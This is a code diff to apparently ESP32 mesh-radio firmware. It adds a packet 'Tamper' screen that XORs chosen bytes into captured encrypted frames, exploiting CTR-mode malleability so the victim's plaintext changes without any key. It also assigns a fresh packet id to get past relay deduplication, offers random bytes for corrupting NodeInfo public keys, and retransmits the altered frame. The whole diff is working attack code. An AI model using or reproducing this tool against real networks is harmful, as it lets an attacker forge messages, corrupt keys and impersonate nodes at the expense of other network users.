@@ -3304,6 +3304,34 @@ static void pktRefresh() {
   if (n > 64) hex += "...";
   infoRow(page_, hex.c_str());
 }
+static lv_obj_t *taPktTOff = nullptr, *taPktTHex = nullptr;  // packet-detail tamper fields
+static void pktTamperKeyCb(lv_event_t *) {  // autofill: 32 random XOR bytes (pubkey corruption)
+  char hx[65];
+  for (int i = 0; i < 32; i++) snprintf(hx + i * 2, 3, "%02x", (unsigned)(esp_random() & 0xff));
+  hx[64] = 0;
+  lv_textarea_set_text(taPktTHex, hx);
+}
+static void pktTamperCb(lv_event_t *) {
+  PktEntry w = s_pktWork;  // work on a copy of the snapshot
+  int n = w.pi.len;
+  if (n < 16) return;
+  uint32_t id = esp_random();  // fresh id -> (from,id) dedup bypass on relays/recipients
+  memcpy(w.pi.bytes + 8, &id, 4);
+  int off = atoi(lv_textarea_get_text(taPktTOff));
+  const char *hx = lv_textarea_get_text(taPktTHex);
+  // XOR hex pairs into the frame at off. CTR malleability: the victim's
+  // decrypted plaintext flips at the same offsets — no channel key needed.
+  for (int i = 0; ; i++) {
+    while (*hx == ' ' || *hx == ':') hx++;
+    if (!isxdigit((unsigned char)hx[0]) || !isxdigit((unsigned char)hx[1])) break;
+    char b3[3] = {hx[0], hx[1], 0};
+    unsigned b = strtoul(b3, nullptr, 16);
+    if (off + i >= 16 && off + i < n) w.pi.bytes[off + i] ^= b;  // never patch the header (except id above)
+    hx += 2;
+  }
+  controlPostBody(CMD_TX_FRAME, w.pi.bytes, w.pi.len);
+  logf("tamper: TX %d B, id->0x%08x, xor@%d", n, (unsigned)id, off);
+}
 static void openPacket(PktEntry *e) {
   if (!e) return;
   s_pktWork = *e;  // SNAPSHOT - the ring slot is live and can be overwritten
@@ -3332,6 +3360,28 @@ static void openPacket(PktEntry *e) {
   lv_obj_set_width(br, LV_SIZE_CONTENT);
   lv_obj_t *tx = addBtn(s_pktBar, LV_SYMBOL_PLAY " TX", pktTxCb);
   lv_obj_set_width(tx, LV_SIZE_CONTENT);
+  // Tamper - CTR malleability: XOR bytes into the captured (still-encrypted)
+  // frame at a chosen offset and re-TX with a FRESH id (dedup bypass). No key
+  // needed: the same offset in the victim's decrypted plaintext flips
+  // identically. NodeInfo pubkey heuristic: offset = len-36 (see
+  // docs/impersonate.md "Tampering WITHOUT keys").
+  lv_obj_t *tbar = hBar(page);
+  taPktTOff = lv_textarea_create(tbar);
+  lv_textarea_set_one_line(taPktTOff, true);
+  char offD[8];
+  snprintf(offD, sizeof(offD), "%d", s_pktWork.pi.len > 36 ? s_pktWork.pi.len - 36 : 16);
+  lv_textarea_set_text(taPktTOff, offD);
+  lv_obj_set_width(taPktTOff, lv_pct(16));
+  focusable(taPktTOff);
+  taPktTHex = lv_textarea_create(tbar);
+  lv_textarea_set_one_line(taPktTHex, true);
+  lv_textarea_set_placeholder_text(taPktTHex, "xor hex");
+  lv_obj_set_width(taPktTHex, lv_pct(52));
+  focusable(taPktTHex);
+  lv_obj_t *kf = addBtn(tbar, "\U0001F511", pktTamperKeyCb);  // autofill 32 random XOR bytes at len-34/36
+  lv_obj_set_width(kf, LV_SIZE_CONTENT);
+  lv_obj_t *tm = addBtn(tbar, LV_SYMBOL_PLAY, pktTamperCb);
+  lv_obj_set_width(tm, LV_SIZE_CONTENT);
   addBack(page, pktBackCb);
   lv_group_focus_obj(lv_obj_get_child(page, 0));  // start at the top; wheel scrolls down
 }
